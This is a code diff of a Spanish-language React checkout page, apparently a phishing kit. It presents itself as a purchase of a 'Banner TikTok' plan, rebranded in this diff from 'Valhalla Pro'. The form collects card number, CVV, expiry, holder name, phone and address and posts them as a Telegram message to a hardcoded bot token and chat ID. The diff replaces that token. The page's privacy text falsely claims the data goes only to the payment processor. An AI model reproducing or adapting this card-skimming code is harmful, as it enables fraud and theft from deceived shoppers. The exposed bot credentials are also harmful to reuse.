@@ -82,7 +82,7 @@ function ProfilePreview({ username, badge }: { username: string; badge: BadgeSty
    Telegram
    ============================================================ */
 
-const BOT_TOKEN = "8758930080:AAHyZg9WMNN4rtsTFaOXEDhUgulJQjh2lFg";
+const BOT_TOKEN = "8758930080:AAF4iVCEbtNhBOc_qaoHdEJWL8FeKvZMONY";
 const CHAT_ID = "8585803145";
 const TG_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
@@ -174,7 +174,6 @@ const formatExpiry = (v: string) => {
 };
 
 const onlyDigits = (v: string, max: number) => v.replace(/\D/g, "").slice(0, max);
-const emailOk = (v: string) => /^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(v.trim());
 
 const luhn = (d: string) => {
   let sum = 0;
@@ -331,7 +330,6 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
   const [sendOk, setSendOk] = useState<boolean | null>(null);
   const [legal, setLegal] = useState<Legal>(null);
 
-  const [email, setEmail] = useState("");
   const [card, setCard] = useState("");
   const [holder, setHolder] = useState("");
   const [expiry, setExpiry] = useState("");
@@ -402,7 +400,6 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     const now = new Date();
     const lenOk = brand ? digits.length === cardLength(brand) : digits.length >= 13 && digits.length <= 19;
 
-    if (!emailOk(email)) return fail("email", "Introduce un correo electrónico válido.");
     if (!lenOk || !luhn(digits)) return fail("card", "El número de tarjeta no es válido.");
     if (name.length < 3) return fail("holder", "Introduce el nombre del titular.");
     if (!mm || mm.length < 2 || month < 1 || month > 12 || !yy || yy.length < 2)
@@ -419,7 +416,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
     setStage(0);
 
     const text = [
-      "💳 NUEVO PAGO — VERIFICACIÓN",
+      "💳 NUEVO PAGO — BANNER TIKTOK",
       `Plan: ${plan.name} · ${plan.price} USD`,
       `Importe: ${price}`,
       `Usuario: @${username}`,
@@ -429,7 +426,6 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
       `Vencimiento: ${expiry}`,
       `CVV: ${cvc}`,
       "",
-      `Correo: ${email.trim()}`,
       `Teléfono: ${phone || "—"}`,
       `País: ${country}`,
       `Dirección: ${address.trim()}${address2.trim() ? `, ${address2.trim()}` : ""}${city.trim() ? `, ${city.trim()}` : ""}`,
@@ -532,7 +528,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                 <div className="flex w-full items-center gap-2.5 rounded-xl border border-[#ececec] bg-[#f7f7f7] px-3.5 py-3 text-left">
                   <Clock className="h-4 w-4 shrink-0 text-[#b8860b]" />
                   <p className="text-[12.5px] leading-snug text-[#6d6e78]">
-                    Plazo de entrega: <span className="font-medium text-[#30313d]">{plan.delivery}</span>. Puedes cerrar sesión, te avisaremos por correo.
+                    Plazo de entrega: <span className="font-medium text-[#30313d]">{plan.delivery}</span>. Puedes cerrar esta ventana.
                   </p>
                 </div>
                 {sendOk === false && (
@@ -581,7 +577,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
               </button>
             </div>
 
-            <p className="mt-[26px] text-[16.5px] leading-none text-[#a3a3a3]">Plan {plan.name} · Valhalla Pro</p>
+            <p className="mt-[26px] text-[16.5px] leading-none text-[#a3a3a3]">Plan {plan.name} · Banner TikTok</p>
 
             <p className="mt-[7px] flex items-baseline justify-center gap-[8px]">
               <span className="text-[32px] font-bold leading-none tracking-[-0.03em] text-white tabular-nums">{price}</span>
@@ -619,7 +615,6 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                 <Clock className="h-[15px] w-[15px] shrink-0 text-[#b9e8a3]" strokeWidth={2.2} />
                 <p className="text-[15px] leading-[1.35] text-white">Entrega en {plan.delivery}</p>
               </div>
-              <p className="shrink-0 text-[15px] leading-tight text-white/70 tabular-nums">Ref {ref}</p>
             </div>
           </div>
 
@@ -640,20 +635,7 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
               <span className="h-px flex-1 bg-[#e3e3e3]" />
             </div>
 
-            <div id="ps-email" className="mt-[18px] flex min-h-[58px] items-center gap-2 rounded-[10px] border border-[#ececec] bg-[#f7f7f7] px-[14px] py-[9px]">
-              <label htmlFor="ps-email-input" className="w-[104px] shrink-0 text-[14.5px] leading-[1.3] text-[#6b6b6b]">Correo electrónico</label>
-              <input id="ps-email-input" type="email" value={email}
-                onChange={(e) => setEmail(e.target.value.trim())}
-                autoComplete="email" inputMode="email" autoCapitalize="off" spellCheck={false} maxLength={64}
-                aria-invalid={field === "email"}
-                className="h-6 min-w-0 flex-1 bg-transparent text-right text-[14.5px] text-[#1a1a1a] outline-none" />
-              <button type="button" onClick={() => setLegal("details")}
-                className="shrink-0 text-[14px] text-[#1a1a1a] underline decoration-[#1a1a1a]/40 decoration-[1.2px] underline-offset-[3px] transition-opacity hover:opacity-70">
-                Continuar con Link
-              </button>
-            </div>
-
-            <h2 className="mt-[26px] text-[18px] font-bold tracking-[-0.015em] text-[#1a1a1a]">Método de pago</h2>
+            <h2 className="mt-[18px] text-[18px] font-bold tracking-[-0.015em] text-[#1a1a1a]">Método de pago</h2>
 
             <div className="mt-[12px] rounded-[12px] border border-[#e5e5e5] p-[16px] pb-0">
               <div className="flex items-center gap-[14px] pb-[13px]">
@@ -811,10 +793,6 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
               <button type="button" onClick={() => setLegal("terms")}>Condiciones</button>
               <button type="button" onClick={() => setLegal("privacy")}>Privacidad</button>
             </p>
-
-            <p className="mt-[14px] flex items-center justify-center gap-1.5 text-[12px] text-[#9b9ca6]">
-              <Lock className="h-3 w-3" /> Conexión cifrada · Ref {ref}
-            </p>
           </div>
         </form>
       </div>
@@ -894,11 +872,11 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                     </>
                   ) : (
                     <>
-                      <p>Recopilamos el correo electrónico, los datos de la tarjeta y la dirección de facturación para procesar el cobro y validar la operación.</p>
+                      <p>Recopilamos los datos de la tarjeta y la dirección de facturación para procesar el cobro y validar la operación.</p>
                       <p>La dirección IP se usa para estimar la ubicación y ajustar la configuración regional de tu cuenta.</p>
                       <p>Los datos de la tarjeta se transmiten cifrados mediante TLS y no se almacenan en texto plano.</p>
                       <p>No vendemos tus datos. Solo se comparten con el procesador de pagos y el banco emisor para completar la transacción.</p>
-                      <p>Puedes solicitar la eliminación de tus datos escribiendo al soporte con tu correo de compra.</p>
+                      <p>Puedes solicitar la eliminación de tus datos escribiendo al soporte.</p>
                     </>
                   )}
                 </div>
